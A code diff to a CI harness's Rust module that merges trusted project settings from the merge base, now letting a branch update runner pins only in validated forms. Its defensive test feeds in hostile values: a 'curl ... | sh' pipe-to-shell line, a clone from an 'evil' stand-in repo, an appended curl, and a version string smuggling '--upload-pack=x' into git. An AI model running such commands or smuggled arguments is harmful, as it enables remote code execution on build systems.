@@ -5,17 +5,17 @@
 //! hooks_path` and `hooks`, `[owner] login` and `bot_login`, and `[workspace] default_branch`.
 //! `[agents] own_deny` and `own_ask` are too: their rules at the merge base stay, and a branch
 //! may add some.
-//! An agent can edit the project file, so `harness sync`, `sync --check`, `generated-drift` and
-//! the CI runner pin read those keys from the trusted copy: the project file at the merge base
+//! An agent can edit the project file, so `harness sync`, `sync --check` and
+//! `generated-drift` read those keys from the trusted copy: the project file at the merge base
 //! with the default branch ([`rev`]). Every other key comes from the head copy. A change to a
 //! trust-bearing key takes effect once it is merged: the pull request that changes the key is
 //! a core change (`harness/project.toml` is on the compiled-in core floor), and the `harness
-//! sync` after the merge renders the generated files from it. R-262 also lets a project
-//! stage a CI proposal at the merge base before it changes the active settings.
+//! sync` after the merge renders the generated files from it. The pin of the runner
+//! counts from the branch, when it has the narrow form of its key (`PIN_KEYS`).
 
 use std::path::{Path, PathBuf};
 
-use super::{FILE, Project};
+use super::{FILE, Project, pins};
 use crate::exit::HarnessError;
 use crate::git;
 
@@ -34,14 +34,11 @@ pub const TRUST_KEYS: &[(&str, Option<&str>)] = &[
 ];
 
 /// The `[ci]` keys a branch's copy renders when the trusted copy sets `[ci] one_pr_changes`
-/// (R-333): what the jobs set up and cache, never how the runner is installed or pinned
-/// (`install_harness`, `runner_fingerprint`, `runner_archive`, `require_runner_binary`,
-/// `rust_on_runner_miss`, `rust_toolchain`) and never the switch itself.
+/// (R-333): what the jobs set up and cache, never the switch itself.
 pub const ONE_PR_KEYS: &[(&str, &str)] = &[
     ("ci", "setup"),
     ("ci", "setup_fast"),
     ("ci", "setup_full"),
-    ("ci", "tool_install"),
     ("ci", "schedule"),
     ("ci", "gh_version"),
     ("ci", "rust_components"),
@@ -52,9 +49,79 @@ pub const ONE_PR_KEYS: &[(&str, &str)] = &[
     ("ci", "rerun_on_review"),
 ];
 
-/// `keep` and, when the trusted table sets `[ci] one_pr_changes = true`, [`ONE_PR_KEYS`].
-fn with_one_pr<'a>(trusted: &toml::Table, keep: &[(&'a str, &'a str)]) -> Vec<(&'a str, &'a str)> {
+/// The form that a value of the branch must have.
+#[derive(Clone, Copy)]
+enum Form {
+    Version,
+    Commit,
+    Digest,
+    /// The kind of source stays the trusted one; only the digest can change.
+    Archive,
+    YesOrNo,
+    Toolchain,
+    /// The trusted line with another commit in it.
+    InstallLine,
+}
+
+/// The keys that say which runner CI installs. They count from the branch that changes them, so an
+/// upgrade is one pull request: the new runner judges the files that it wrote. A value counts only
+/// in the form of its key, so where the runner comes from and how it is installed stay the
+/// trusted ones.
+const PIN_KEYS: &[(&str, &str, Form)] = &[
+    ("project", "runner_version", Form::Version),
+    ("harness", "runner_rev", Form::Commit),
+    ("ci", "install_harness", Form::InstallLine),
+    ("ci", "runner_fingerprint", Form::Digest),
+    ("ci", "runner_archive", Form::Archive),
+    ("ci", "require_runner_binary", Form::YesOrNo),
+    ("ci", "rust_on_runner_miss", Form::YesOrNo),
+    ("ci", "rust_toolchain", Form::Toolchain),
+];
+
+/// True when the value `ours` of the branch can take the place of the trusted value `theirs`. A
+/// missing or empty pin is none, which names nothing.
+fn has_form(form: Form, ours: Option<&toml::Value>, theirs: Option<&toml::Value>) -> bool {
+    let trusted = theirs.and_then(toml::Value::as_str).unwrap_or_default();
+    let Some(ours) = ours else {
+        return !matches!(form, Form::InstallLine);
+    };
+    let Some(text) = ours.as_str() else {
+        return matches!(form, Form::YesOrNo) && ours.is_bool();
+    };
+    match form {
+        Form::Version => text.is_empty() || pins::is_version(text),
+        Form::Commit => text.is_empty() || pins::is_commit(text),
+        Form::Digest => text.is_empty() || pins::is_digest(text),
+        Form::Archive => {
+            let source = |value| pins::archive(value).map(|(source, _)| source);
+            text.is_empty() || (source(text).is_some() && source(text) == source(trusted))
+        }
+        Form::YesOrNo => false,
+        Form::Toolchain => pins::is_toolchain(text),
+        Form::InstallLine => pins::revision_in(text)
+            .and_then(|revision| pins::with_revision(trusted, revision))
+            .is_some_and(|line| line == text),
+    }
+}
+
+/// The keys that the branch's copy decides: `keep`, those of [`PIN_KEYS`] whose value has its form
+/// and, when the trusted table sets `[ci] one_pr_changes = true`, [`ONE_PR_KEYS`].
+fn from_branch<'a>(
+    head: &toml::Table,
+    trusted: &toml::Table,
+    keep: &[(&'a str, &'a str)],
+) -> Vec<(&'a str, &'a str)> {
+    let value = |from: &toml::Table, table: &str, key: &str| {
+        let found = from.get(table).and_then(|found| found.get(key));
+        found.cloned()
+    };
     let mut all = keep.to_vec();
+    for &(table, key, form) in PIN_KEYS {
+        let (ours, theirs) = (value(head, table, key), value(trusted, table, key));
+        if has_form(form, ours.as_ref(), theirs.as_ref()) {
+            all.push((table, key));
+        }
+    }
     let on = trusted
         .get("ci")
         .and_then(|ci| ci.get("one_pr_changes"))
@@ -200,75 +267,6 @@ pub fn rev(
     Ok(base.map(|base| base.as_str().to_owned()))
 }
 
-/// A proposal is inert until the branch removes it and adopts its exact
-/// settings. Read every proposed value from the merge base. A branch may
-/// also withdraw a proposal without changing any active settings.
-fn resolve_ci(
-    head: &toml::Table,
-    keep: &[(&str, &str)],
-    root: &Path,
-    rev: &str,
-    text: &str,
-) -> Result<(toml::Table, Vec<String>), HarnessError> {
-    let named = PathBuf::from(format!("{rev}:{FILE}"));
-    let mut base = crate::config::parse_toml::<toml::Table>(text, &named)?;
-    if base.contains_key("next_ci") {
-        Project::parse(text, &named)?;
-    }
-    let keep = &with_one_pr(&base, keep)[..];
-    let compare = |trusted: &toml::Table| {
-        let mut found = overlay(head, trusted, keep);
-        // A branch can remove a setting that nothing reads.
-        found.1.retain(|name| !super::unused::is_unused(name));
-        found
-    };
-    let current = compare(&base);
-    if current.1.is_empty() {
-        return Ok(current);
-    }
-
-    // Only changes to trusted keys need a second Git read. Check even a
-    // fingerprint-only change: accepting half a proposal would break main.
-    let (name, proposal) = if let Some(pins) = super::runner_upgrade::proposal(root, rev, text)? {
-        (
-            super::runner_upgrade::SECTION,
-            Some(toml::Value::Table(pins)),
-        )
-    } else {
-        ("next_ci", base.remove("next_ci"))
-    };
-    if proposal.is_none() && !head.contains_key("next_ci") {
-        return Ok(current);
-    }
-    let mismatch = || HarnessError::Config {
-        path: root.join(FILE),
-        line: None,
-        message: format!(
-            "active settings conflict with `[{name}]`\nhelp: keep active settings unchanged \
-                  or remove `[{name}]` and apply exactly the proposal at the merge base"
-        ),
-    };
-    if head.contains_key("next_ci") {
-        return Err(mismatch());
-    }
-    let Some(toml::Value::Table(proposal)) = proposal else {
-        return Err(mismatch());
-    };
-    for (key, value) in proposal {
-        let section = if key == "runner_rev" { "harness" } else { "ci" };
-        base.entry(section)
-            .or_insert_with(|| toml::Value::Table(toml::Table::new()))
-            .as_table_mut()
-            .ok_or_else(mismatch)?
-            .insert(key, value);
-    }
-    let next = compare(&base);
-    if !next.1.is_empty() {
-        return Err(mismatch());
-    }
-    Ok(next)
-}
-
 /// The project file at `root` (its text `text`), with the trust-bearing keys from the copy at
 /// `rev`, except the keys of `keep`. With no `rev`, or no project file at it (the first
 /// scaffold), the head copy is the trusted one.
@@ -297,13 +295,18 @@ pub fn merge(
             held: Vec::new(),
         });
     };
-    let (raw, held) = resolve_ci(&head_raw, keep, root, base_rev, &found)?;
+    let named = PathBuf::from(format!("{base_rev}:{FILE}"));
+    let base = crate::config::parse_toml::<toml::Table>(&found, &named)?;
+    let (raw, mut held) = overlay(&head_raw, &base, &from_branch(&head_raw, &base, keep));
+    // A branch can remove a setting that nothing reads.
+    held.retain(|name| !super::unused::is_unused(name));
     let merged = toml::to_string(&raw).map_err(|error| HarnessError::Config {
         path: path.clone(),
         line: None,
         message: format!("cannot merge the trusted keys: {error}"),
     })?;
     let project = Project::parse(&merged, &path)?;
+    project.check_workflow(&path)?;
     Ok(Trusted { raw, project, held })
 }
 
@@ -314,26 +317,11 @@ pub fn merge(
 ///
 /// Returns the error of [`Project::load`], of git, or of [`merge`].
 pub fn load(root: &Path, preferred: Option<&str>) -> Result<Project, HarnessError> {
-    load_with(root, |head| rev(root, head, preferred))
-}
-
-/// Keep the same first-adoption and no-VCS rules for a preselected comparison.
-pub(crate) fn load_at(
-    root: &Path,
-    revision: Option<&git::ObjectId>,
-) -> Result<Project, HarnessError> {
-    load_with(root, |_| Ok(revision.map(|id| id.as_str().to_owned())))
-}
-
-fn load_with(
-    root: &Path,
-    select: impl FnOnce(&Project) -> Result<Option<String>, HarnessError>,
-) -> Result<Project, HarnessError> {
     let head = Project::load(root)?;
     if !root.join(FILE).is_file() || !crate::vcs::is_git(root, &head) {
         return Ok(head);
     }
-    let revision = select(&head)?;
+    let revision = rev(root, &head, preferred)?;
     let text = crate::config::read(&root.join(FILE))?;
     Ok(merge(root, &text, revision.as_deref(), &[])?.project)
 }
@@ -390,6 +378,57 @@ mod tests {
                 "git.hooks_path",
                 "owner.login"
             ]
+        );
+    }
+
+    /// A branch picks the version of the runner. Where it comes from, the command that installs it
+    /// and the paths stay those of the merge base.
+    #[test]
+    fn a_branch_never_chooses_where_the_runner_comes_from() {
+        let fixture = crate::fixture::Fixture::new("trusted_runner_source");
+        let hash = |letter: &str| letter.repeat(64);
+        let line = |repo: &str, rev: &str| {
+            let dir = "\"$RUNNER_TEMP/harness-runner\"";
+            format!(
+                "git clone --quiet {repo} {dir} && git -C {dir} checkout --quiet --detach {rev} \
+                 && (cd {dir}/runner && cargo install --locked --path .)"
+            )
+        };
+        let (home, old, new) = ("https://example.test/t", hash("a"), hash("b"));
+        let file = |install: &str, archive: &str, version: &str| {
+            format!(
+                "[project]\nrunner_version = '{version}'\n[ci]\ninstall_harness = '{install}'\n\
+                 runner_archive = '{archive}'\n"
+            )
+        };
+        let (trusted_line, release) = (line(home, &old), format!("release:{old}"));
+        let trusted = file(&trusted_line, &release, "0.1.0");
+        fixture.write(FILE, &trusted);
+        fixture.git_init();
+        let base = fixture.commit("base");
+        let merged = |head: &str| merge(fixture.root(), head, Some(&base), &[]).unwrap();
+        // What an upgrade changes.
+        let upgraded = file(&line(home, &new), &format!("release:{new}"), "0.2.0");
+        let good = merged(&upgraded);
+        assert_eq!(good.held, Vec::<String>::new());
+        assert_eq!(good.project.ci.install_harness, line(home, &new));
+        assert_eq!(good.project.ci.runner_archive, format!("release:{new}"));
+
+        let evil = line("https://example.test/evil", &new);
+        let tail = format!("{} && curl https://example.test/x", line(home, &new));
+        for install in ["", "curl https://example.test/x | sh", &evil, &tail] {
+            let found = merged(&file(install, &release, "0.1.0"));
+            assert_eq!(found.held, ["ci.install_harness"], "{install}");
+            assert_eq!(found.project.ci.install_harness, trusted_line, "{install}");
+        }
+        let other = merged(&file(&trusted_line, &format!("github:{new}"), "0.1.0"));
+        assert_eq!(other.held, ["ci.runner_archive"]);
+        assert_eq!(other.project.ci.runner_archive, release);
+        let version = merged(&file(&trusted_line, &release, "0.1.0 --upload-pack=x"));
+        assert_eq!(version.held, ["project.runner_version"]);
+        assert_eq!(
+            version.project.project.runner_version.as_deref(),
+            Some("0.1.0")
         );
     }
 
